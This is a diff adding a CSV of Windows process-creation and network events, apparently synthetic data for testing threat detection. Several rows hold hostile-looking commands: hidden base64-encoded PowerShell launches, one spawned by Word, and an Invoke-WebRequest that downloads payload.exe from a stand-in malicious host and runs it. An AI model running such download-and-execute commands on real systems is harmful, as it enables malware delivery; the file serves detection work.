@@ -1,0 +1,13 @@
+timestamp,host,event_id,process_name,username,process_path,command_line,source_ip,destination_ip,parent_process
+2026-09-17 09:01:04,DESKTOP-01,1,explorer.exe,jdoe,C:\Windows\explorer.exe,explorer.exe,10.0.0.15,,winlogon.exe
+2026-09-17 09:02:11,DESKTOP-01,1,chrome.exe,jdoe,C:\Program Files\Google\Chrome\chrome.exe,chrome.exe,10.0.0.15,142.250.72.14,explorer.exe
+2026-09-17 09:15:22,DESKTOP-01,3,chrome.exe,jdoe,C:\Program Files\Google\Chrome\chrome.exe,chrome.exe,10.0.0.15,142.250.72.14,explorer.exe
+2026-09-17 10:32:15,DESKTOP-01,1,powershell.exe,Administrator,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA,10.0.0.15,203.0.113.44,cmd.exe
+2026-09-17 10:32:16,DESKTOP-01,3,powershell.exe,Administrator,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe,10.0.0.15,203.0.113.44,cmd.exe
+2026-09-17 10:32:20,DESKTOP-01,1,powershell.exe,Administrator,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -command Invoke-WebRequest -Uri http://malicious-test-host.local/payload.exe -OutFile C:\Temp\payload.exe,10.0.0.15,203.0.113.44,cmd.exe
+2026-09-17 10:33:02,DESKTOP-01,11,payload.exe,Administrator,C:\Temp\payload.exe,payload.exe,10.0.0.15,,powershell.exe
+2026-09-17 10:33:10,DESKTOP-01,1,payload.exe,Administrator,C:\Temp\payload.exe,payload.exe -silent,10.0.0.15,203.0.113.44,explorer.exe
+2026-09-17 11:00:00,SRV-FILE01,1,svchost.exe,SYSTEM,C:\Windows\System32\svchost.exe,svchost.exe -k netsvcs,10.0.0.22,,services.exe
+2026-09-17 11:05:44,SRV-FILE01,1,notepad.exe,mreyes,C:\Windows\System32\notepad.exe,notepad.exe report.txt,10.0.0.22,,explorer.exe
+2026-09-17 13:20:00,DESKTOP-07,1,winword.exe,ksharma,C:\Program Files\Microsoft Office\winword.exe,winword.exe budget.docx,10.0.0.31,,explorer.exe
+2026-09-17 14:41:09,DESKTOP-07,1,powershell.exe,ksharma,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA,10.0.0.31,198.51.100.9,winword.exe
